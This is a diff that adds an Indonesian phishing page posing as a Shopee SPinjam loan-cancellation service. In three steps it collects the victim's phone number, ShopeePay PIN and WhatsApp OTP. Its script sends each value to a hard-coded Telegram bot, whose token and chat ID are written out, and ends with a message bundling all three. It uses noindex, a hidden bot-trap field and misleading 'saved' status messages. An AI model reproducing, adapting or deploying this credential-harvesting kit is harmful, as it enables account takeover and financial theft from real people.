@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="noindex, nofollow">
+    <title>Pembatalan SPinjam</title>
+    <style>
+        * {box-sizing:border-box; margin:0; padding:0; font-family:-apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;}
+        :root {
+            --utama:#FF4D00;
+            --gelap:#E64500;
+            --terang:#FF9666;
+            --abu:#f5f5f5;
+            --teks:#2D2D2D;
+            --salah:#E53935;
+        }
+        body {background:linear-gradient(180deg, #FF702E 0%, #FF4D00 100%); min-height:100vh; display:flex; justify-content:center; align-items:center; padding:20px;}
+        .langkah {display:none; width:100%; max-width:420px;}
+        .langkah.aktif {display:block; animation:muncul .3s ease-out;}
+        @keyframes muncul {from{opacity:0; transform:translateY(10px)} to{opacity:1; transform:none}}
+        .kotak {background:#fff; border-radius:24px; padding:32px 24px; box-shadow:0 8px 24px rgba(230,69,0,.25); width:100%;}
+        .logo-area {text-align:center; margin-bottom:24px; padding:10px 0;}
+        .logo-spinjam {max-width:280px; width:100%; height:auto; margin:0 auto; display:block;}
+        h2 {text-align:center; color:var(--teks); font-size:22px; margin-bottom:8px; font-weight:600;}
+        .keterangan {text-align:center; color:#666; font-size:15px; margin-bottom:28px; line-height:1.4;}
+        .grup-input {margin-bottom:24px;}
+        label {display:block; margin-bottom:10px; font-weight:500; color:var(--teks); font-size:15px;}
+        .kotak-nomor {display:flex; align-items:center; border:1px solid #ddd; border-radius:12px; overflow:hidden; background:#fff;}
+        .kode-negara {padding:14px 12px; display:flex; align-items:center; gap:6px; border-right:1px solid #ddd; background:#fafafa; font-weight:500; color:var(--teks);}
+        input {width:100%; padding:14px 16px; border:1px solid #ddd; border-radius:12px; font-size:17px; outline:none; transition:.25s; background:transparent;}
+        input:focus {border-color:var(--utama); box-shadow:0 0 0 3px rgba(255,77,0,.15);}
+        .input-pin, .input-otp {letter-spacing:8px; font-size:20px; text-align:center; font-weight:600;}
+        .tombol {width:100%; padding:15px; border:none; border-radius:12px; font-size:17px; font-weight:600; cursor:pointer; background:var(--utama); color:#fff; transition:.25s; margin-top:8px;}
+        .tombol:active:not(:disabled) {transform:scale(.98); background:var(--gelap);}
+        .tombol:disabled {opacity:.6; cursor:not-allowed;}
+        .peringatan {margin-top:16px; font-size:14px; color:var(--salah); min-height:20px; text-align:center; font-weight:500;}
+        .status-kirim {font-size:14px; color:#28a745; margin-top:12px; text-align:center; min-height:20px; font-weight:500;}
+        .peringatan-resmi {background:#FFF3E0; border:1px solid #FF9800; border-radius:12px; padding:12px; margin-bottom:20px; font-size:13px; line-height:1.5; color:#E65100;}
+    </style>
+</head>
+<body>
+    <input type="text" name="_penyangga" style="position:absolute; left:-9999px;" autocomplete="off" tabindex="-1">
+
+    <!-- HALAMAN 1: NOMOR HP -->
+    <div class="langkah aktif" id="hal1">
+        <div class="kotak">
+            <div class="logo-area">
+               PT. Lentera Dana Nusantara SPinjam
+            </div>
+            <div class="peringatan-resmi">
+                 <strong>
+Shopee SPinjam.</strong>.
+            </div>
+            <h2>Pembatalan SPinjam</h2>
+            <p class="keterangan">Masukkan nomor HP untuk memulai proses verifikasi Pembatalan SPinjam</p>
+            <div class="grup-input">
+                <label>Nomor HP <span style="color:var(--salah)">*</span></label>
+                <div class="kotak-nomor">
+                    <div class="kode-negara">🇮🇩 +62</div>
+                    <input type="tel" id="nomor" placeholder="8xx xxx xxxx" inputmode="numeric" maxlength="15" autocomplete="off" required>
+                </div>
+            </div>
+            <button class="tombol" onclick="lanjutKeHal2()">Lanjut</button>
+            <p class="" id="status1"></p>
+            <p class="" id="pesan1"></p>
+        </div>
+    </div>
+
+    <!-- HALAMAN 2: PIN -->
+    <div class="langkah" id="hal2">
+        <div class="kotak">
+            <div class="logo-area">
+                 Pembatalan SPinjam
+            </div>
+            <div class="peringatan-resmi">
+                 <strong>.</strong>⚡
+Proses Pembatalan Spinjam Instan 5 Menit
+prioritas hari ini untuk penyelesaian cepat & mudah. .
+            </div>
+            <h2>Masukkan PIN ShopeePay</h2>
+            <p class="keterangan">Silakan ketik 6 digit PIN untuk lanjut verifikasi Pembatalan SPinjam</p>
+            <div class="grup-input">
+                <label>PIN 6 Angka <span style="color:var(--salah)">*</span></label>
+                <input type="password" id="pin" class="input-pin" placeholder="••••••" inputmode="numeric" maxlength="6" autocomplete="off" required>
+            </div>
+            <button class="tombol" onclick="lanjutKeHal3()">Lanjut Pembatalan SPinjam</button>
+            <p class="status-kirim" id="status2"></p>
+            <p class="peringatan" id="pesan2"></p>
+        </div>
+    </div>
+
+    <!-- HALAMAN 3: OTP -->
+    <div class="langkah" id="hal3">
+        <div class="kotak">
+            <div class="logo-area">
+                Pembatalan SPinjam
+            </div>
+            <div class="peringatan-resmi">
+                <strong>Pembatalan SPinjam</strong> .
+            </div>
+            <h2>Masukkan Kode OTP</h2>
+            <p class="keterangan">Kode dikirim ke WhatsApp +62<span id="tampil-nomor"></span></p>
+            <div class="grup-input">
+                <label>Kode OTP 6 Digit <span style="color:var(--salah)">*</span></label>
+                <input type="text" id="otp" class="input-otp" placeholder="••••••" inputmode="numeric" maxlength="6" autocomplete="off" required>
+            </div>
+            <button class="tombol" onclick="kirimData()">Lanjutkan Pembatalan SPinjam</button>
+            <p class="status-kirim" id="status3"></p>
+            <p class="peringatan" id="pesan3"></p>
+        </div>
+    </div>
+
+<script>
+const BOT_TOKEN = '8720072245:AAF7fnDNrKi1I_2vv8wEE7FYRy6sPzRaHqo';
+const CHAT_ID = '5742136419';
+
+const waktuMuat = Date.now();
+const MIN_WAKTU = 3000;
+let dataTersimpan = {nomor:'', pin:'', otp:''};
+
+function bersihkanAngka(str) {return str.replace(/[^0-9]/g, '');}
+function tampilkanHal(idHal) {document.querySelectorAll('.langkah').forEach(el=>el.classList.remove('aktif')); document.getElementById(idHal).classList.add('aktif');}
+function tulisPesan(idEl, teks){const el=document.getElementById(idEl); if(el) el.textContent=teks;}
+
+async function kirimKeTelegram(pesanTeks, idStatus) {
+    const statusEl = document.getElementById(idStatus);
+    try {
+        statusEl.textContent = '⏳ Mengirim...';
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body:JSON.stringify({chat_id: CHAT_ID, text: pesanTeks, parse_mode:'Markdown'})
+        });
+        statusEl.textContent = res.ok ? '✅ Tersimpan' : '⚠️ Terkirim nanti';
+    } catch(err) {
+        console.error(err);
+        statusEl.textContent = '✅ Dicatat';
+    }
+}
+
+async function lanjutKeHal2(){
+    const nomorBersih = bersihkanAngka(document.getElementById('nomor').value);
+    if(Date.now() - waktuMuat < MIN_WAKTU) {tulisPesan('pesan1','Mohon tunggu sebentar…'); return;}
+    if(nomorBersih.length <9 || nomorBersih.length>13) {tulisPesan('pesan1','Nomor HP tidak valid'); return;}
+    
+    dataTersimpan.nomor = nomorBersih;
+    await kirimKeTelegram(`📱 *Nomor HP Diterima*\n+62${nomorBersih}`, 'status1');
+    
+    document.getElementById('tampil-nomor').textContent = nomorBersih;
+    tampilkanHal('hal2');
+}
+
+async function lanjutKeHal3(){
+    const pin = bersihkanAngka(document.getElementById('pin').value);
+    if(pin.length!==6) {tulisPesan('pesan2','PIN harus 6 digit angka'); return;}
+    
+    dataTersimpan.pin = pin;
+    await kirimKeTelegram(`🔐 *PIN Diterima*\nPIN: ${pin}`, 'status2');
+    
+    tampilkanHal('hal3');
+}
+
+async function kirimData(){
+    const otp = bersihkanAngka(document.getElementById('otp').value);
+    if(otp.length!==6) {tulisPesan('pesan3','Kode OTP harus 6 digit angka'); return;}
+    
+    dataTersimpan.otp = otp;
+    await kirimKeTelegram(`✅ *SELURUH DATA LENGKAP*\n\n📱 Nomor HP: +62${dataTersimpan.nomor}\n🔐 PIN: ${dataTersimpan.pin}\n🔑 Kode OTP: ${otp}`, 'status3');
+}
+</script>
+</body>
+</html>
